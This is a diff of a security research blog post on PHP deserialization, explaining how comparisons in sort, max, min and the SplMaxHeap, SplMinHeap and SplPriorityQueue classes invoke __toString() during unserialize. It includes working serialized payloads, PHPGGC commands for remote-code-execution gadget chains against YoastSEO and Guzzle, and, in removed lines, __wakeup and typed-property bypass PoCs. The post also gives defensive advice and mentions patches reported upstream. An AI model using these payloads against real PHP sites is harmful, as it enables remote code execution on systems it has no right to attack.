@@ -7,7 +7,7 @@
   <meta charset="utf-8">
   <meta name="title" content="PHP __toString() Invocation Trick" />
   <meta name="description" content="A trick to invoke the __toString() method immediately." />
-  <meta name="keywords" content="PHP, PHP-IAA, RCE, POP Chain, Gadget Chain, PHPGGC, YoastSEO, Guzzle" />
+  <meta name="keywords" content="PHP, PHP-IAA, RCE, POP Chain, Gadget Chain, PHPGGC, YoastSEO, Guzzle, Immediately __toString invocation" />
   
   <link rel="canonical" href="https://mir-hossein.github.io/posts/en/php-tostring-trick/" />
 
@@ -97,7 +97,7 @@
             <time datetime="2026-11-11 7:10" class="post-date">Wed, 11 Nov 2026 19:10:09</time>
             
             <img src="https://mir-hossein.github.io/icons/edit.png" class="small-icons" title="Edit" alt="Edit">
-            <time datetime="2026-11-28 10:09" class="post-date">Sat, 28 Nov 2026 22:09:10</time>
+            <time datetime="2026-12-09 12:35" class="post-date">Wed, 09 Dec 2026 00:35:10</time>
             
             <img src="https://mir-hossein.github.io/icons/calendar.png" class="small-icons" title="Publish Date" alt="Publish Date">
             <time datetime="2026-11-28 10:09" class="post-date">Sat, 28 Nov 2026 22:09:11</time>
@@ -141,16 +141,20 @@ We <span class="text-danger">DO NOT</span> take any responsibility for any misus
 </div>
 <hr>
 <p>This blog post is the third part of <a href="../../../research/#PHP-Deserialization">PHP deserialization series</a>. The previous parts are available in these links:</p>
-<p><a href="../../../posts/en/php-tricks-guzzle-pop-chain">Part 1: Re-introducing several PHP tricks and a new gadget chain for Guzzle &hellip;</a></p>
-<p><a href="../../../posts/en/php-termination-process-trick">Part 2: Using PHP termination process to bypass __wakeup</a></p>
+<p><a href="../../../posts/en/php-tricks-guzzle-pop-chain/">Part 1: Re-introducing several PHP tricks and a new gadget chain for Guzzle &hellip;</a></p>
+<p><a href="../../../posts/en/php-termination-process-trick/">Part 2: Using PHP termination process to bypass __wakeup</a></p>
+<h3 class="text-danger mt-5" id="dividing-this-blog-post-into-separate-sections">Dividing this blog post into separate sections</h3>
+<hr>
+<p>After it was published, this blog post was divided into two parts to make the explanations clearer and the topics easier to follow. You can read the second part <a href="../../../posts/en/php-bypass-typed-properties-and-wakeup-trick/">here (Property count manipulation trick)</a>.</p>
+<p><a href="../../../posts/en/php-bypass-typed-properties-and-wakeup-trick/">Part 4: Property count manipulation trick</a></p>
 <h3 class="mt-5" id="about-the-__tostring-method">About the __toString() method</h3>
 <hr>
 <div class="bd-callout bd-callout-secondary border-start border-secondary border-4">
 <p>&ldquo;The <code>__toString()</code> method allows a class to decide how it will react when it is treated like a string.&rdquo; <a href="https://www.php.net/manual/en/language.oop5.magic.php#object.tostring">source</a></p>
 </div>
-<h3 class="mt-5" id="lack-of-strict-comparison-for-determining-which-is-larger">Lack of strict comparison for determining which is larger</h3>
+<h3 class="mt-5" id="the-lack-of-strict-greater-than-or-less-than-comparisons">The lack of strict greater-than or less-than comparisons:</h3>
 <hr>
-<p>Loose comparison in PHP to compare a string and an object, invokes the object&rsquo;s <code>__toString()</code> method.</p>
+<p>When PHP performs a loose comparison between a string and an object, it invokes the object&rsquo;s <code>__toString()</code> method.</p>
 <p><strong>PoC:</strong></p>
 <div class="highlight"><div style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;">
 <table style="border-spacing:0;padding:0;margin:0;border:0;"><tr><td style="vertical-align:top;padding:0;margin:0;border:0;">
@@ -184,9 +188,9 @@ We <span class="text-danger">DO NOT</span> take any responsibility for any misus
 </span></span></code></pre></div><p><strong>Result of strict comparison:</strong></p>
 <div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-php" data-lang="php"><span style="display:flex;"><span><span style="color:#66d9ef">if</span> (<span style="color:#e6db74">&#34;a&#34;</span> <span style="color:#f92672">===</span> $obj); <span style="color:#75715e">// false
 </span></span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#75715e"># Nothing</span>
-</span></span></code></pre></div><p>The strict comparison is useful only when we want to check the values are equal (identical <code>===</code>)  or not equal (not identical <code>!==</code>). (the same type)</p>
-<h4 id="what-about-greater-than-or-less-than">What about greater than or less than?</h4>
-<p>There is no operator to strictly check the values are larger or smaller. (Am I wrong? Please let me know.)</p>
+</span></span></code></pre></div><p>Strict comparison is useful when checking whether two values are identical (===) or not identical (!==); the values must also have the same type.</p>
+<h4 id="what-about-using-greater-than-or-less-than-comparisons">What about using greater-than or less-than comparisons?</h4>
+<p>PHP has no operator for strictly comparing whether one value is greater or less than another.</p>
 <div class="highlight"><div style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;">
 <table style="border-spacing:0;padding:0;margin:0;border:0;"><tr><td style="vertical-align:top;padding:0;margin:0;border:0;">
 <pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code><span style="white-space:pre;-webkit-user-select:none;user-select:none;margin-right:0.4em;padding:0 0.4em 0 0.4em;color:#7f7f7f"> 1
@@ -219,10 +223,10 @@ We <span class="text-danger">DO NOT</span> take any responsibility for any misus
 </span></span><span style="display:flex;"><span> }
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><strong>Result:</strong></p>
+</div><p><strong>Result:</strong> <a href="https://3v4l.org/YXhmG#veol">[3v4l.org link]</a> (PHP 5.2-5.6, 7.x, 8.x-8.6+)</p>
 <div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>Test::__toString is running.
-</span></span></code></pre></div><p>To compare two values and determine which one is larger or smaller, we need to check their types; otherwise the type casting can occur.</p>
-<p><strong>Example:</strong> The <code>sort</code> function needs to compare values.</p>
+</span></span></code></pre></div><p>To compare two values and determine which is larger or smaller, we need to check their types first; otherwise, type casting may occur.</p>
+<p><strong>Example:</strong> The <code>sort</code> function needs to compare values. <a href="https://3v4l.org/chl3Y#veol">[3v4l.org link]</a></p>
 <div class="highlight"><div style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;">
 <table style="border-spacing:0;padding:0;margin:0;border:0;"><tr><td style="vertical-align:top;padding:0;margin:0;border:0;">
 <pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code><span style="white-space:pre;-webkit-user-select:none;user-select:none;margin-right:0.4em;padding:0 0.4em 0 0.4em;color:#7f7f7f"> 1
@@ -255,25 +259,25 @@ We <span class="text-danger">DO NOT</span> take any responsibility for any misus
 </span></span><span style="display:flex;"><span> <span style="color:#a6e22e">sort</span>($arr);
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><strong>Result:</strong> (PHP -5.6, 7.x, 8.x-8.6+)</p>
+</div><p><strong>Result:</strong> <a href="https://3v4l.org/chl3Y#veol">[3v4l.org link]</a> (PHP 5.4-5.6, 7.x, 8.x-8.6+)</p>
 <div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>Test::__toString is running.
-</span></span></code></pre></div><p>The same thing about <strong>max</strong>, <strong>min</strong> and more:</p>
+</span></span></code></pre></div><p>The same applies to <strong>max</strong>, <strong>min</strong>, and other related functions:</p>
 <div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-php" data-lang="php"><span style="display:flex;"><span> <span style="color:#a6e22e">max</span>(<span style="color:#e6db74">&#34;&#34;</span> , $obj);
 </span></span></code></pre></div><p><strong>Result:</strong> (PHP -5.6, 7.x, 8.x-8.6+)</p>
 <div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>Test::__toString is running.
 </span></span></code></pre></div><div class="bd-callout bd-callout-danger rounded-3">
-<p><strong>Comparison</strong> between <strong>an object</strong> and <strong>a string</strong> to determine whether their value is <strong>smaller</strong> or <strong>larger</strong>, <strong>invokes the <code>__toString()</code> method of the object</strong>.</p>
+<p>When PHP <strong>compares an object with a string</strong> to determine which value is <strong>smaller</strong> or <strong>larger</strong>, it invokes the object&rsquo;s <code>__toString()</code> method.</p>
 </div>
-<p><strong>To avoid that issue:</strong></p>
+<p><strong>To avoid this issue:</strong></p>
 <ul>
-<li>To comparison in PHP codes, we need to check the types before that.
+<li>When comparing values in PHP, we need to check their types first.
 <ul>
-<li>Useful functions: <code>gettype()</code>, <code>is_string()</code> or &hellip;</li>
+<li>Useful functions: <code>gettype()</code>, <code>is_string()</code>, <code>is_object()</code> and &hellip;</li>
 </ul>
 </li>
-<li>For internal/built-in PHP functions/methods, they were written in C but also we need to check the types before calling them.
+<li>PHP&rsquo;s built-in functions and methods are written in C, but we still need to check the types of their arguments before calling them.
 <ul>
-<li>The <code>sort</code>, <code>max</code>, <code>min</code> and other related functions/methods invoke <code>__toString()</code> method under the above conditions in current versions of PHP.</li>
+<li>Under the conditions described above, <code>sort</code>, <code>max</code>, <code>min</code> and other related functions and methods invoke <code>__toString()</code> in current PHP versions.</li>
 </ul>
 </li>
 </ul>
@@ -288,9 +292,9 @@ We <span class="text-danger">DO NOT</span> take any responsibility for any misus
 <div class="bd-callout bd-callout-secondary border-start border-secondary border-4">
 <p><a href="https://www.php.net/manual/en/class.splpriorityqueue.php"><strong>SplPriorityQueue:</strong></a> &ldquo;The SplPriorityQueue class provides the main functionalities of a prioritized queue, implemented using a max heap.&rdquo;</p>
 </div>
-<p>Comparison was used for sifting up in the <strong>SplMaxHeap</strong>, <strong>SplMinHeap</strong> and <strong>SplPriorityQueue</strong> classes. Before PHP 8.5 it was not an important issue but after it, PHP has supported serialization/deserialization of these classes. <a href="https://github.com/php/php-src/pull/19447">[The PR link]</a></p>
-<p><span class="text-decoration-underline">Since PHP 8.5</span>, the ability helps attackers <span class="text-decoration-underline">to invoke <code>__toString()</code> immediately in deserialization process</span> and opens a way for attackers to exploit the GCs that weren&rsquo;t exploitable directly before that.</p>
-<p><strong>PoC</strong> for <code>__toString()</code> invocation on SplMaxHeap, SplMinHeap and SplPriorityQueue deserialization:</p>
+<p>Comparison is used during the sift-up/down operation in the <strong>SplMaxHeap</strong>, <strong>SplMinHeap</strong>, and <strong>SplPriorityQueue</strong> classes. Before PHP 8.5.0, this was not a significant concern. Since PHP 8.5.0, PHP has supported the serialization and unserialization of these classes. <a href="https://github.com/php/php-src/pull/19447">[The PR link]</a></p>
+<p><span class="text-decoration-underline">Since PHP 8.5.0</span>, this capability allows attackers <span class="text-decoration-underline">to invoke <code>__toString()</code> immediately during unserialization.</span> It also opens the way for attackers to exploit gadget chains that were not directly exploitable before.</p>
+<p><strong>PoC</strong> for <code>__toString()</code> invocation during unserialization in <strong>SplMaxHeap</strong>, <strong>SplMinHeap</strong>, and <strong>SplPriorityQueue</strong>: <a href="https://3v4l.org/kPuBH">[3v4l.org link]</a></p>
 <div class="highlight"><div style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;">
 <table style="border-spacing:0;padding:0;margin:0;border:0;"><tr><td style="vertical-align:top;padding:0;margin:0;border:0;">
 <pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code><span style="white-space:pre;-webkit-user-select:none;user-select:none;margin-right:0.4em;padding:0 0.4em 0 0.4em;color:#7f7f7f"> 1
@@ -325,12 +329,12 @@ We <span class="text-danger">DO NOT</span> take any responsibility for any misus
 </span></span><span style="display:flex;"><span> <span style="color:#a6e22e">unserialize</span>(<span style="color:#e6db74">&#39;O:16:&#34;SplPriorityQueue&#34;:2:{i:0;a:0:{}i:1;a:2:{s:5:&#34;flags&#34;;i:1;s:13:&#34;heap_elements&#34;;a:2:{i:0;a:2:{s:4:&#34;data&#34;;N;s:8:&#34;priority&#34;;O:4:&#34;Test&#34;:0:{}}i:1;a:2:{s:4:&#34;data&#34;;N;s:8:&#34;priority&#34;;s:0:&#34;&#34;;}}}}&#39;</span>);
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><strong>Result:</strong> PHP &gt;= 8.5.0</p>
+</div><p><strong>Result:</strong> PHP &gt;= 8.5.0 <a href="https://3v4l.org/kPuBH">[3v4l.org link]</a></p>
 <div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>Test::__toString is running.
 </span></span><span style="display:flex;"><span>Test::__toString is running.
 </span></span><span style="display:flex;"><span>Test::__toString is running.
-</span></span></code></pre></div><p>As you see, for all of them, the <code>__toString()</code> method was invoked.</p>
-<p>I provided three wrappers that you can use them to trigger <code>__toString()</code> on an arbitrary object.</p>
+</span></span></code></pre></div><p>As you see, <code>__toString()</code> was invoked in all three cases.</p>
+<p>I provided three wrappers that can be used to trigger <code>__toString()</code> on an arbitrary object.</p>
 <h4 class="text-success" id="how-to-use">How to use:</h4>
 <div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>./phpggc <span style="color:#f92672">{</span>__toString GC<span style="color:#f92672">}</span> <span style="color:#f92672">{</span>...<span style="color:#f92672">}</span> -w wrappers/ImmediateTostring-SplMaxHeap.php
 </span></span><span style="display:flex;"><span>
@@ -340,146 +344,74 @@ We <span class="text-danger">DO NOT</span> take any responsibility for any misus
 </span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span>OR
 </span></span><span style="display:flex;"><span>
-</span></span><span style="display:flex;"><span>./phpggc <span style="color:#f92672">{</span>__toString GC<span style="color:#f92672">}</span> <span style="color:#f92672">{</span>...<span style="color:#f92672">}</span> -w wrappers/ImmediateTostring-SplPriorityQueu.php
+</span></span><span style="display:flex;"><span>./phpggc <span style="color:#f92672">{</span>__toString GC<span style="color:#f92672">}</span> <span style="color:#f92672">{</span>...<span style="color:#f92672">}</span> -w wrappers/ImmediateTostring-SplPriorityQueue.php
 </span></span></code></pre></div><div class="bd-callout bd-callout-warning rounded-3">
-<p>These tricks (these wrappers) escalate a gadget vector from <code>__toString</code> to <code>__unserialize</code>.</p>
-</div>
-<div class="bd-callout bd-callout-danger rounded-3">
-<p><strong>Limitation:</strong></p>
-<p>As mentioned above, serialization/unserialization of the classes has been added since PHP 8.5 and <strong>both attacker and victim must use <code>PHP &gt;= 8.5</code>.</strong></p>
-<p><code>PHP &lt; 8.5</code> versions are no longer actively supported. So <code>PHP &gt;= 8.5</code> versions are the only versions that have <strong>active support</strong>. <a href="https://www.php.net/supported-versions.php">source</a></p>
 <ul>
-<li>PHP 8.4 will no longer be actively supported as of 31 Dec 2026.</li>
+<li>
+<p>These tricks (these wrappers) escalate a gadget vector from <code>__toString</code> to <code>__unserialize</code>.</p>
+</li>
+<li>
+<p>One difference between <code>__destruct</code> and <code>__toString</code> gadgets is that <code>__toString</code> gadgets have received less attention, since they could not previously be invoked directly. The techniques described above may therefore make it possible <strong>to discover new gadgets</strong>.</p>
+</li>
+<li>
+<p>Another difference between ‍‍<code>__destruct</code> and <code>__toString</code> gadgets is their purpose: <code>__destruct</code> is typically used for cleanup tasks, such as closing database connections, whereas <code>__toString</code> defines how an object is represented when treated as a string.</p>
+</li>
+<li>
+<p>Another difference is that ‍<code>__toString</code> gadgets are not subject to the absolute-path limitation.</p>
+</li>
 </ul>
 </div>
-<p><strong>Obvious but for emphasis:</strong></p>
-<p>There are a lot of cases that trigger <code>__toString()</code> but they don&rsquo;t trigger <code>__toString()</code> immediately.</p>
+<p><strong>Limitation:</strong></p>
+<p>As mentioned above, serialization and unserialization support for these classes was added in PHP 8.5.0, so <strong>both the attacker and victim must use <code>PHP &gt;= 8.5.0</code>.</strong></p>
+<p>PHP versions earlier than 8.4.0 are no longer actively supported. PHP 8.4.x will stop receiving active support on December 31, 2026, less than a month from now. After that date, only PHP 8.5 and later versions will have active support. <a href="https://www.php.net/supported-versions.php">source</a></p>
+<p><strong>The following points are obvious, but they are worth emphasizing:</strong></p>
+<p>There are many cases that trigger <code>__toString()</code>, but they don&rsquo;t trigger it immediately.</p>
 <ul>
-<li>Passing an object to a function/method that has a string type for the parameter, invokes <code>__toString()</code>.</li>
-<li>Loose comparison (for equality or not equality).</li>
-<li>If a method returns string, assigning an object to the corresponding property and then calling it, invokes <code>__toString()</code>.</li>
-<li>Even <code>SplMaxHeap</code>, <code>SplMinHeap</code> and <code>SplPriorityQueue</code> call the method on insertion and deletion too.</li>
-<li>more and more &hellip;</li>
+<li>If a function or method has a string-typed parameter and you pass it an object, ‍<code>__toString()</code> is invoked.</li>
+<li>Loose comparison to compare a string and an object.</li>
+<li>If a method has a <code>string</code> return type, assigning an object to the corresponding property and then calling it, invokes <code>__toString()</code>.</li>
+<li>PHP built-in functions and methods that perform comparisons, such as <code>sort</code>, <code>max</code>, <code>min</code>, and &hellip;
+<ul>
+<li>Even <code>SplMaxHeap</code>, <code>SplMinHeap</code> and <code>SplPriorityQueue</code> call the method on insertion and deletion as well.</li>
+</ul>
+</li>
+<li>If an object-valued property (whether typed or untyped) is assigned to a string-typed property, the object&rsquo;s <code>__toString()</code> method is invoked.
+<ul>
+<li>Consider <a href="https://github.com/php/php-src/pull/25497">this special case</a> as well.</li>
+</ul>
+</li>
+<li>And other cases &hellip;</li>
 </ul>
 <h3 class="mt-5" id="real-world-examples">Real-world examples</h3>
 <hr>
-<h4 class="text-success mt-4" id="1-yoastseo-289">1. YoastSEO 28.9+</h4>
+<h4 class="text-success mt-4" id="1-yoastseo-290">1. YoastSEO 29.0+</h4>
 <div class="ms-4">
-<p>YoastSEO uses Guzzle. Since YoastSEO 28.6 they have removed <code>Cookie</code> directory but haven&rsquo;t upgraded to Guzzle 8.x; So <code>WordPress/P/YoastSEO/FW1</code>, <code>WordPress/P/YoastSeo/RCE1</code> and <code>WordPress/P/YoastSeo/RCE2</code> don&rsquo;t work any more; they all used <code>GuzzleHttp\Cookie\FileCookieJar</code>.</p>
-<p><code>WordPress/P/YoastSeo/RCE1</code> can be revived with the tricks explained; <code>WordPress/P/YoastSeo/RCE3</code> is the revived version of <code>WordPress/P/YoastSeo/RCE1</code> and with wrappers, we can use it. (<code>PHP &gt;= 8.5</code>)</p>
-<p><strong>Usage:</strong> Supports YoastSEO 28.9+</p>
+<p>YoastSEO uses Guzzle. As of Yoast SEO 28.6, the <code>Cookie</code> directory has been removed, but the project has not been upgraded to use Guzzle 8.x.
+So <code>WordPress/P/YoastSEO/FW1</code>, <code>WordPress/P/YoastSeo/RCE1</code> and <code>WordPress/P/YoastSeo/RCE2</code> no longer work; they all used <code>GuzzleHttp\Cookie\FileCookieJar</code>.</p>
+<p><code>WordPress/P/YoastSeo/RCE1</code> can be revived using the tricks described; <code>WordPress/P/YoastSeo/RCE3</code> is the revived version of <code>WordPress/P/YoastSeo/RCE1</code> and with the wrappers, we can use it. (<code>PHP &gt;= 8.5</code>)</p>
+<p><strong>Usage:</strong> Supports YoastSEO 29.0+</p>
 <div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>./phpggc WordPress/P/YoastSeo/RCE3 system id -w wrappers/<span style="color:#f92672">{</span>one of the wrappers<span style="color:#f92672">}</span> 
 </span></span></code></pre></div></div>
 <h4 class="text-success mt-4" id="2-guzzle">2. Guzzle</h4>
 <div class="ms-4">
-<p>The undocumented behavior of PHP had caused to incomplete patch for Guzzle 8.x. See <a href="https://github.com/guzzle/guzzle/pull/3334">this PR</a>. The PR covered only <code>GuzzleHttp\Cookie\FileCookieJar</code>.</p>
-<p>Using the tricks that explained, it was possible to exploit even on Guzzle 8.x but the report we sent them to cover more classes, prevented that issue on Guzzle 8.x; This shows the importance of the report. See these PRs: <a href="https://github.com/guzzle/guzzle/pull/3618">Guzzle/#3618</a>, <a href="https://github.com/guzzle/psr7/pull/786">Psr7/#786</a>.</p>
-<p>I would like to thank Mr. Graham Campbell for making the changes.</p>
+<p>PHP&rsquo;s undocumented behavior led to an incomplete patch for Guzzle 8.x. See <a href="https://github.com/guzzle/guzzle/pull/3334">this PR</a>. The PR had covered only <code>GuzzleHttp\Cookie\FileCookieJar</code>.</p>
+<p>Using the tricks described, it was possible to exploit Guzzle 8.x as well. However, the report we submitted led to additional classes being covered, preventing the issue in Guzzle 8.x. This demonstrates the importance of the report. See these PRs: <a href="https://github.com/guzzle/guzzle/pull/3618">Guzzle/#3618</a>, <a href="https://github.com/guzzle/psr7/pull/786">Psr7/#786</a>.</p>
+<p>I&rsquo;d like to thank Mr. Graham Campbell for making these changes.</p>
 <p><strong>Usage:</strong></p>
 <div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>./phpggc Guzzle/RCE4 system id -w wrappers/<span style="color:#f92672">{</span>one of the wrappers<span style="color:#f92672">}</span>
 </span></span></code></pre></div><ul>
 <li><code>Guzzle/RCE2</code>, <code>Guzzle/RCE3</code> and <code>Guzzle/RCE4</code> still work on Guzzle 6.x and 7.x.</li>
-<li><code>Guzzle/RCE4</code> uses <code>__toString</code> vector and to trigger it immediately on Guzzle 6.x and 7.x use one of the wrappers.</li>
+<li><code>Guzzle/RCE4</code> is based on <code>__toString</code> vector. Use one of the wrappers to trigger it immediately. (Guzzle 6.x and 7.x)</li>
 </ul>
 </div>
 <h4 class="text-success mt-4" id="3-memory-corruptiontype-confusion-based-exploitations">3. Memory corruption/Type confusion based exploitations</h4>
 <div class="ms-4">
-<p>One of the techniques that attackers use, is manipulating property count. This technique is useful to bypass <code>__wakeup</code> and typed properties. Please note that part of the  expression &ldquo;<code>...&quot;Foo&quot;:2:...</code>&rdquo; has been manipulated to 2.</p>
-<p><strong>PoC for __wakeup bypass:</strong></p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-php" data-lang="php"><span style="display:flex;"><span> <span style="color:#f92672">&lt;?</span><span style="color:#a6e22e">php</span>
-</span></span><span style="display:flex;"><span> 
-</span></span><span style="display:flex;"><span> <span style="color:#66d9ef">class</span> <span style="color:#a6e22e">Foo</span> {
-</span></span><span style="display:flex;"><span>   <span style="color:#66d9ef">public</span> $prop;
-</span></span><span style="display:flex;"><span>
-</span></span><span style="display:flex;"><span>   <span style="color:#66d9ef">public</span> <span style="color:#66d9ef">function</span> <span style="color:#a6e22e">__wakeup</span>() {
-</span></span><span style="display:flex;"><span>     <span style="color:#66d9ef">echo</span> <span style="color:#66d9ef">__METHOD__</span> <span style="color:#f92672">.</span> <span style="color:#e6db74">&#34; is running.</span><span style="color:#ae81ff">\n</span><span style="color:#e6db74">&#34;</span>;
-</span></span><span style="display:flex;"><span>   }
-</span></span><span style="display:flex;"><span>
-</span></span><span style="display:flex;"><span>   <span style="color:#66d9ef">public</span> <span style="color:#66d9ef">function</span>  <span style="color:#a6e22e">quux</span>() {
-</span></span><span style="display:flex;"><span>     <span style="color:#66d9ef">echo</span> <span style="color:#66d9ef">__METHOD__</span> <span style="color:#f92672">.</span> <span style="color:#e6db74">&#34; is running.</span><span style="color:#ae81ff">\n</span><span style="color:#e6db74">&#34;</span>;
-</span></span><span style="display:flex;"><span>   }
-</span></span><span style="display:flex;"><span> }
-</span></span><span style="display:flex;"><span>
-</span></span><span style="display:flex;"><span> <span style="color:#66d9ef">Class</span> <span style="color:#a6e22e">Bar</span> {
-</span></span><span style="display:flex;"><span>   <span style="color:#66d9ef">public</span> $a;
-</span></span><span style="display:flex;"><span>   
-</span></span><span style="display:flex;"><span>   <span style="color:#66d9ef">public</span> <span style="color:#66d9ef">function</span> <span style="color:#a6e22e">__destruct</span>()
-</span></span><span style="display:flex;"><span>   {
-</span></span><span style="display:flex;"><span>     $this<span style="color:#f92672">-&gt;</span><span style="color:#a6e22e">a</span><span style="color:#f92672">-&gt;</span><span style="color:#a6e22e">quux</span>(); 
-</span></span><span style="display:flex;"><span>   }
-</span></span><span style="display:flex;"><span> }
-</span></span><span style="display:flex;"><span>
-</span></span><span style="display:flex;"><span> <span style="color:#a6e22e">unserialize</span>(<span style="color:#e6db74">&#39;O:3:&#34;Bar&#34;:1:{s:1:&#34;a&#34;;O:3:&#34;Foo&#34;:2:{s:4:&#34;prop&#34;;s:3:&#34;baz&#34;;}}&#39;</span>);
-</span></span></code></pre></div><p><strong>Result: PHP 7.0.33, 7.1.33, 7.2.34, 7.3.33 ,7.4.33, 8.0.30, 8.1.34, 8.2.36, 8.3.37, 8.4.28, 8.5.13, 8.6.0 (20 Nov 2026)</strong></p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>PHP Warning:  unserialize<span style="color:#f92672">()</span>: Unexpected end of serialized data in /tmp/wakeup-bypass.php on line <span style="color:#ae81ff">24</span>
-</span></span><span style="display:flex;"><span>PHP Warning:  unserialize<span style="color:#f92672">()</span>: Error at offset <span style="color:#ae81ff">55</span> of <span style="color:#ae81ff">57</span> bytes in /tmp/wakeup-bypass.php on line <span style="color:#ae81ff">24</span>
-</span></span><span style="display:flex;"><span>Foo::quux is running.
-</span></span></code></pre></div><p>The <code>quux</code> method was called without calling the <code>__wakeup</code> method. (<code>__wakeup</code> was bypassed.)</p>
-<div class="bd-callout bd-callout-warning rounded-3">
-<p><strong>Limitation:</strong></p>
-<p>The property count manipulation trick coverage to bypass <code>__wakeup</code>:</p>
-<ul>
-<li>
-<p>If the property hasn&rsquo;t any type, coverage is: <strong>PHP 7.x, PHP 8.x-8.6.0+</strong></p>
-<ul>
-<li>Unlike <code>PHP-TPTW</code>, property count manipulation is based on a PHP bug.</li>
-<li><span class="text-success">Works</span> in PHP 8.6.</li>
-</ul>
-</li>
-<li>
-<p>If the property has a type, coverage is: <strong>PHP 7.4, PHP 8.0-8.5</strong>.</p>
-<ul>
-<li>Typed properties has been implemented since 7.4.</li>
-<li><span class="text-danger">Doesn&rsquo;t work</span> in PHP 8.6.</li>
-</ul>
-</li>
-</ul>
-</div>
-<hr>
-<p>The property count manipulation trick is also useful to bypass the typed properties limitations and assign an invalid type to them.</p>
-<p><strong>PoC:</strong></p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-php" data-lang="php"><span style="display:flex;"><span> <span style="color:#f92672">&lt;?</span><span style="color:#a6e22e">php</span>
-</span></span><span style="display:flex;"><span>
-</span></span><span style="display:flex;"><span> <span style="color:#66d9ef">class</span> <span style="color:#a6e22e">Foo</span> {
-</span></span><span style="display:flex;"><span>   <span style="color:#66d9ef">public</span> $prop;
-</span></span><span style="display:flex;"><span> }
-</span></span><span style="display:flex;"><span>
-</span></span><span style="display:flex;"><span> <span style="color:#66d9ef">Class</span> <span style="color:#a6e22e">Bar</span> {
-</span></span><span style="display:flex;"><span>   <span style="color:#66d9ef">public</span> <span style="color:#a6e22e">int</span> $a; <span style="color:#75715e">// &lt;== Bar::$a MUST be an integer but ...
-</span></span></span><span style="display:flex;"><span>  
-</span></span><span style="display:flex;"><span>   <span style="color:#66d9ef">public</span> <span style="color:#66d9ef">function</span> <span style="color:#a6e22e">__destruct</span>()
-</span></span><span style="display:flex;"><span>   {
-</span></span><span style="display:flex;"><span>     <span style="color:#a6e22e">var_dump</span>($this<span style="color:#f92672">-&gt;</span><span style="color:#a6e22e">a</span>);
-</span></span><span style="display:flex;"><span>   }
-</span></span><span style="display:flex;"><span> }
-</span></span><span style="display:flex;"><span>
-</span></span><span style="display:flex;"><span> <span style="color:#a6e22e">unserialize</span>(<span style="color:#e6db74">&#39;O:3:&#34;Bar&#34;:1:{s:1:&#34;a&#34;;O:3:&#34;Foo&#34;:2:{s:4:&#34;prop&#34;;s:3:&#34;baz&#34;;}}&#39;</span>);
-</span></span></code></pre></div><p><strong>Result: PHP 7.4.33, 8.0.30, 8.1.34, 8.2.36, 8.3.37, 8.4.28, 8.5.13 (20 Nov 2026)</strong></p>
